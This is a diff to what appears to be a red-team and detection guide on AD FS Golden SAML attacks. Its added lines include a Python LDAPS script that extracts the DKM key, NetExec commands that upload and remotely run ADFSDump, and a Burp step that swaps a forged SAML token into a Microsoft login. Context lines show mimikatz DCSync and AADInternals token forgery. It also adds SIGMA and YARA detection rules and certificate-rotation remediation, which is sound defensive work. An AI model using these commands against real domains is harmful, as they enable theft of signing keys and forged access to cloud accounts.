@@ -185,7 +185,7 @@ with open('EncryptedPfx.bin', 'wb') as f:
 "
 ```
 
-### Method 2 — Direct LDAP Query
+### Method 2 — Direct LDAP Query (PowerShell & Python)
 
 ```powershell
 $dkmDN = (Get-AdfsProperties).DkmContainerDn
@@ -194,7 +194,39 @@ $dkmKey = if ($dkmObject.thumbnailPhoto) { $dkmObject.thumbnailPhoto } else { $d
 [System.IO.File]::WriteAllBytes('DKMkey.bin', $dkmKey)
 ```
 
-### Method 3 — DCSync & DPAPI
+```python
+#!/usr/bin/env python3
+# ldap_dkm_extract.py — Extract DKM key via LDAPS (pip install ldap3)
+import ldap3, sys
+
+server = ldap3.Server('<DC_FQDN>', port=636, use_ssl=True)
+conn = ldap3.Connection(server, user='<DOMAIN>\\<USERNAME>', password='<PASSWORD>', authentication=ldap3.NTLM)
+if not conn.bind():
+    sys.exit(f"[-] Bind failed: {conn.result}")
+
+conn.search(
+    search_base='CN=CryptoPolicy,CN=<GUID>,CN=ADFS,CN=Microsoft,CN=Program Data,DC=<DOMAIN>,DC=<TLD>',
+    search_filter='(objectClass=*)',
+    attributes=['thumbnailPhoto', 'l'],
+)
+for entry in conn.entries:
+    val = entry['thumbnailPhoto'].value or entry['l'].value
+    if val:
+        with open('DKMkey.bin', 'wb') as f:
+            f.write(val if isinstance(val, bytes) else val.encode())
+        print('[+] Saved DKMkey.bin')
+        break
+conn.unbind()
+```
+
+### Method 3 — DCSync, DPAPI & Remote Execution (`nxc`)
+
+```bash
+# Locate AD FS server and deploy/run ADFSDump remotely via NetExec
+nxc smb <INTERNAL_CIDR> -u '<USERNAME>' -p '<PASSWORD>' --shares | grep -i adfs
+nxc smb <ADFS_HOST> -u '<USERNAME>' -p '<PASSWORD>' --put-file ADFSDump.exe 'C:\Temp\ADFSDump.exe'
+nxc smb <ADFS_HOST> -u '<USERNAME>' -p '<PASSWORD>' -x 'C:\Temp\ADFSDump.exe /domain:<DOMAIN>'
+```
 
 ```cmd
 mimikatz.exe "lsadump::dcsync /domain:<DOMAIN> /guid:{<DKM_OBJECT_GUID>}" exit
@@ -271,6 +303,8 @@ $token = New-AADIntSAMLToken -UserName '<TARGET_USER>@<DOMAIN>' -ImmutableID $im
   -Issuer 'http://sts.<DOMAIN>/adfs/services/trust' -PfxFileName 'C:\temp\signing_cert.pfx' -PfxPassword ''
 $accessToken = Get-AADIntAccessTokenUsingExternalToken -Token $token -Resource 'https://graph.microsoft.com'
 ```
+
+> **Manual Browser Redemption (Burp Suite):** Intercept the browser POST to `https://login.microsoftonline.com` containing the `wresult=` parameter, replace `wresult` with the URL-encoded forged SAML token from `ADFSpoof`, and forward the request.
 
 ---
 
@@ -382,7 +416,77 @@ Have AD FS in environment?
 
 * **AD FS Admin Log:** `299`/`1200` (token issued), `403` (validation failure), `410`/`411`/`412` (RP/claims trust modified), `501` (claims issuance changed), `1000` (service started).
 * **Security / PowerShell Logs:** `4662` (AD object access on `CN=ADFS,CN=Microsoft,CN=Program Data` / `CryptoPolicy`), `4688` (`ADFSDump.exe`, `sqlcmd`), `4104` (PowerShell script block logging for `AADInternals` / `ADFSDump` / `ADFSpoof`), `7045` (new service installed), `1132`–`1136` (AD FS Auditing for insecure DKM ACLs).
-* **Remediate Golden SAML:** Rotating the AD FS token-signing certificate **twice in rapid succession** is required to purge the secondary/previous cert and invalidate forged tokens:
+### SIGMA & YARA Detection Rules
+
+```yaml
+# SIGMA: AD FS Certificate Extraction / Forgery Execution (PowerShell 4104)
+title: AD FS Certificate Extraction Tool Execution
+logsource:
+  product: windows
+  service: powershell/operational
+  category: ps_script
+detection:
+  selection:
+    EventID: 4104
+    ScriptBlockText|contains:
+      - 'ADFSDump'
+      - 'Export-AADIntADFSSigningCertificate'
+      - 'Get-AADIntADFSConfiguration'
+      - 'New-AADIntSAMLToken'
+      - 'Install-AADIntPTASpy'
+      - 'ADFSpoof'
+  condition: selection
+level: high
+```
+
+```yaml
+# SIGMA: AD FS DKM Container Access (Security 4662)
+title: AD FS DKM Container Access
+logsource:
+  product: windows
+  service: security
+detection:
+  selection:
+    EventID: 4662
+    ObjectName|contains:
+      - 'CN=ADFS'
+      - 'CN=Microsoft,CN=Program Data'
+      - 'CryptoPolicy'
+    AccessMask|contains: '0x1'
+  filter:
+    SubjectUserName|endswith: '$'
+    SubjectUserName|contains: 'ADFS'
+  condition: selection and not filter
+level: high
+```
+
+```text
+// YARA: ADFSDump & FoggyWeb/MagicWeb DLL indicators
+rule ADFS_Dump_Tool {
+    strings:
+        $s1 = "ADFSDump" ascii wide nocase
+        $s2 = "EncryptedPFX" ascii wide nocase
+        $s3 = "DKMKey" ascii wide nocase
+        $s4 = "Microsoft##WID" ascii wide nocase
+        $s5 = "ServiceSettings" ascii wide nocase
+    condition:
+        3 of ($s1, $s2, $s3, $s4, $s5)
+}
+
+rule ADFS_Backdoor_DLL {
+    strings:
+        $magic1 = "BeginProcessClaims" ascii wide
+        $magic2 = "Microsoft.IdentityServer.Diagnostics" ascii wide
+        $foggy1 = "version.dll" ascii wide
+        $foggy2 = "ADFS\\" ascii wide
+    condition:
+        (($magic1 and $magic2) or ($foggy1 and $foggy2)) and uint16(0) == 0x5A4D
+}
+```
+
+### Remediating Golden SAML
+
+Rotating the AD FS token-signing certificate **twice in rapid succession** is required to purge the secondary/previous cert and invalidate forged tokens:
 
 ```powershell
 Update-AdfsCertificate -CertificateType Token-Signing -Urgent
